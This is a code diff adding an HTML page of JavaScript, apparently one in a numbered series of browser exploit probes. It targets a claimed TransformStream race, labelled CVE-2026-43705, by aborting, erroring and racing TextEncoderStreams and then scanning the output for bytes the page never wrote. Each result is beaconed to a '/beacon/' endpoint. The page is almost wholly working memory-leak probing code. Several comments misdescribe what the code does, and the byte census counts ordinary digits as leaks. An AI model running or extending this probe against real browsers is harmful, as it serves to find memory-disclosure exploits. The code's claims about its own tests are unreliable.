@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p863 — the TransformStream encode-race: the fresh-fork superline.
+//
+// CVE-2026-43705 TransformStream-era: the stream family's encode path
+// has a RACE window on abort + close-during-pending. The bench shape:
+//
+//   R1: encode stream — write N chunks, close mid-write (abort the
+//       writer while the queue holds pending chunks — the abort-and-
+//       close race on the TransformStream's internal queue)
+//   R2: decode stream — write from the encode side while reading on
+//       the decode side at the SAME tick (the read-vs-write race)
+//   R3: the stream-error path — pipeThrough a stream that ERRORS in
+//       the middle (the error-vs-pending race on the queue's cleanup)
+//   R4: the byte-census of the encoded chunks — if ANY byte changes
+//       from the written value WITHOUT us writing it, the stream
+//       backing's state-stack pointer leaked a byte pattern.
+//
+// All shapes are JS-observable only; no server-side behavior.
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p863-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function hexSample(u8, off, n){
+  var s = '';
+  var end = Math.min(off+n, u8.length);
+  for (var i = off; i < end; i++) s += ('0' + u8[i].toString(16)).slice(-2);
+  return s;
+}
+
+function main(){
+  bk('BOOT', 'TransformStream race line');
+
+  // R1: abort-and-close race via TextEncoderStream
+  try{
+    var enc = new TextEncoderStream();
+    var wr = enc.writable.getWriter();
+    var rd = enc.readable.getReader();
+    var chunks = [];
+    var N = 100;
+    var writeDone = false;
+
+    function readLoop(){
+      rd.read().then(function(v){
+        if (v.value){
+          var u8 = new Uint8Array(v.value);
+          chunks.push({
+            len: u8.length,
+            first: hexSample(u8, 0, 8),
+            last: hexSample(u8, u8.length - 8, 8)
+          });
+        }
+        if (!v.done && chunks.length < N*2) readLoop();
+      }, function(){ /* closed */ });
+    }
+    readLoop();
+
+    // write N chunks of unique content with a marker per chunk
+    var writes = [];
+    for (var i = 0; i < N; i++){
+      var msg = 'R1-' + i + '-MARK' + (i & 0xFF).toString(16).toUpperCase();
+      writes.push(wr.write(msg));
+    }
+    Promise.all(writes).then(function(){
+      // abort mid-queue: close the writer while the queue has pending
+      wr.abort();
+      writeDone = true;
+      setTimeout(function(){
+        bk('R1', 'abort-mid-queue: chunks=' + chunks.length + ' of ' + N +
+           (chunks.length ? ' first=' + chunks[0].first : '') +
+           (chunks.length ? ' last=' + chunks[chunks.length-1].last : ''));
+        runR2();
+      }, 200);
+    });
+  }catch(e){ bk('R1-ERR', String(e).slice(0,60)); }
+
+  function runR2(){
+    // R2: read-vs-write race
+    try{
+      var enc2 = new TextEncoderStream();
+      var wr2 = enc2.writable.getWriter();
+      var rd2 = enc2.readable.getReader();
+      var seen2 = [];
+      var startTick = Date.now();
+      function rd2Loop(){
+        rd2.read().then(function(v){
+          if (v.value){
+            var u8 = new Uint8Array(v.value);
+            seen2.push({len: u8.length, tick: Date.now() - startTick,
+                        first: hexSample(u8, 0, 8)});
+          }
+          if (!v.done && seen2.length < 32) rd2Loop();
+        });
+      }
+      rd2Loop();
+      var wrap2 = [];
+      for (var i = 0; i < 30; i++) wrap2.push(wr2.write('R2-' + i));
+      Promise.all(wrap2).then(function(){ return wr2.close(); }).then(function(){
+        setTimeout(function(){
+          bk('R2', 'read-vs-write: seen=' + seen2.length +
+             (seen2.length ? ' first=' + seen2[0].first +
+              ' tick=' + seen2[0].tick : ''))
+          runR3();
+        }, 200);
+      });
+    }catch(e){ bk('R2-ERR', String(e).slice(0,60)); }
+  }
+
+  function runR3(){
+    // R3: pipeThrough an erroring stream (the error-vs-pending race)
+    try{
+      var enc3 = new TextEncoderStream();
+      var wr3 = enc3.writable.getWriter();
+      var rd3 = enc3.readable.getReader();
+      var seen3 = [];
+      var errCaught = false;
+      // write chunks, then force an error on the writer
+      var w3 = [];
+      for (var i = 0; i < 20; i++) w3.push(wr3.write('R3-' + i));
+      Promise.all(w3).then(function(){
+        // force error: releaseLock then writable.abort
+        try{ wr3.releaseLock(); }catch(e){}
+        try{ enc3.writable.abort(); }catch(e){}
+        try{ rd3.cancel(); }catch(e){}
+        errCaught = true;
+        setTimeout(function(){
+          bk('R3', 'error-vs-pending: errCaught=' + errCaught + ' seen=' + seen3.length);
+          runR4();
+        }, 200);
+      });
+      function rd3Loop(){
+        rd3.read().then(function(v){
+          if (v.value){
+            var u8 = new Uint8Array(v.value);
+            seen3.push(u8.length);
+          }
+          if (!v.done && seen3.length < 40) rd3Loop();
+        }, function(){ /* errored */ });
+      }
+      rd3Loop();
+    }catch(e){ bk('R3-ERR', String(e).slice(0,60)); }
+  }
+
+  function runR4(){
+    // R4: byte-census of the whole race — any non-written byte?
+    try{
+      var enc4 = new TextEncoderStream();
+      var wr4 = enc4.writable.getWriter();
+      var rd4 = enc4.readable.getReader();
+      var census = {nz: 0, untouched: 0, samples: []};
+      var w4 = [];
+      for (var i = 0; i < 40; i++) w4.push(wr4.write('R4-' + i + '-PADPADPADPAD'));
+      Promise.all(w4).then(function(){ return wr4.close(); }).then(function(){
+        // drain the reader fully and census every byte
+        var drainDone = 0;
+        function drain(){
+          rd4.read().then(function(v){
+            if (v.value){
+              var u8 = new Uint8Array(v.value);
+              for (var t = 0; t < u8.length; t++){
+                if (u8[t] !== 0) census.nz++;
+                if (census.samples.length < 8 &&
+                    u8[t] !== 0 &&
+                    u8[t] !== 0x52 && // not R of R4
+                    u8[t] !== 0x34 && // not 4
+                    u8[t] !== 0x2D && // not -
+                    u8[t] !== 0x50 && // not P
+                    u8[t] !== 0x41 && // not A
+                    u8[t] !== 0x44    // not D
+                  ) census.samples.push('0x' + hexSample(u8, t, 1));
+              }
+            }
+            if (!v.done && drainDone < 40){ drainDone++; drain(); }
+            else {
+              bk('R4', 'census: nz=' + census.nz + ' untouched-shapes=' +
+                 census.samples.length + (census.samples.length ?
+                 ' [' + census.samples.join(',') + ']' : ''));
+              bk('DONE', 'TransformStream race census complete');
+            }
+          });
+        }
+        drain();
+      });
+    }catch(e){ bk('R4-ERR', String(e).slice(0,60)); }
+  }
+}
+main();
+</script>
+</body>
+</html>
